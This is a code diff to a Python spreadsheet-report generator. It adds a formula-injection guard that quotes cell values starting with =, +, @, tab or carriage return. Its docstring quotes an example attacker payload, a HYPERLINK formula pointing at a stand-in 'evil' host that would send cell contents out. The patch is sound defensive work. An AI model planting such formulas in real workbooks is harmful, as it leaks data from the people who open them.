@@ -107,6 +107,31 @@ ALIGN_CENTER = Alignment(horizontal="center", vertical="center")
 ALIGN_RIGHT = Alignment(horizontal="right", vertical="center")
 ALIGN_WRAP_LEFT = Alignment(horizontal="left", vertical="center", wrap_text=True)
 
+# A tab / CR also opens a formula, but spelling them as escapes here would make this
+# line unreadable in the diff; chr() keeps it literal and obvious.
+FORMULA_PREFIXES = ("=", "+", "@", chr(9), chr(13))
+
+
+def safe_cell(v):
+    """FORMULA-INJECTION GUARD - wrap every value handed to ws.cell().
+
+    openpyxl writes any string starting with "=" into the sheet as a live formula
+    rather than as text. Several columns here are fed by free text an operator typed
+    into the mismatch-reason box (data/reasons/<date>.json): the Remark column, the
+    reason-name column in section 4, and the customer/description columns. So a note
+    like   =HYPERLINK("http://evil/?x="&F2,"ตรวจล็อต")   arrives in the manager's
+    daily workbook as a clickable formula, and the WEBSERVICE/DDE variants can pull
+    data out of the machine that opens it.
+
+    Excel's own rule is to neutralise a leading =, +, @, tab or CR; prefixing a single
+    quote makes Excel display the text literally. Non-strings pass through untouched,
+    so wrapping every cell is safe.
+    """
+    if isinstance(v, str) and v[:1] in FORMULA_PREFIXES:
+        return "'" + v
+    return v
+
+
 def auto_fit_columns(ws, max_len_dict=None):
     """ปรับความกว้างคอลัมน์ให้อ่านง่ายพอดีเนื้อหา"""
     for col in ws.columns:
@@ -288,7 +313,7 @@ def build_dashboard_summary_sheet(ws, data, clean_date):
         row_type = r_data[5]
         row_vals = r_data[:5]
         for c_idx, val in enumerate(row_vals, start=1):
-            cell = ws.cell(row=r_offset, column=c_idx, value=val)
+            cell = ws.cell(row=r_offset, column=c_idx, value=safe_cell(val))
             if row_type == "TOTAL":
                 cell.font = FONT_BODY_BOLD
                 cell.fill = FILL_TOTAL
@@ -368,7 +393,7 @@ def build_dashboard_summary_sheet(ws, data, clean_date):
         is_mismatch_batch = (b_mis_qty > 0)
 
         for c_idx, v in enumerate(row_vals, start=1):
-            cell = ws.cell(row=curr_row, column=c_idx, value=v)
+            cell = ws.cell(row=curr_row, column=c_idx, value=safe_cell(v))
             cell.font = FONT_CODE if c_idx in [2, 3] else FONT_BODY
             cell.border = BORDER_BOX
             if c_idx == 1:
@@ -445,7 +470,7 @@ def build_dashboard_summary_sheet(ws, data, clean_date):
 
             vals = [r_idx, r_name, r_lines, line_pct, f"{r_qty:,}", qty_pct]
             for c_idx, val in enumerate(vals, start=1):
-                cell = ws.cell(row=r_curr, column=c_idx, value=val)
+                cell = ws.cell(row=r_curr, column=c_idx, value=safe_cell(val))
                 cell.border = BORDER_BOX
                 if c_idx == 1:
                     cell.alignment = ALIGN_CENTER
@@ -601,7 +626,7 @@ def build_so_batches_detail_sheet(ws, data, clean_date):
         remark_col = 14 if is_non_tms else 13
 
         for c_idx, v in enumerate(row_vals, start=1):
-            cell = ws.cell(row=curr_row, column=c_idx, value=v)
+            cell = ws.cell(row=curr_row, column=c_idx, value=safe_cell(v))
             cell.font = FONT_CODE if c_idx in [2, 3, 6, 8, 9] else FONT_BODY
             cell.border = BORDER_BOX
 
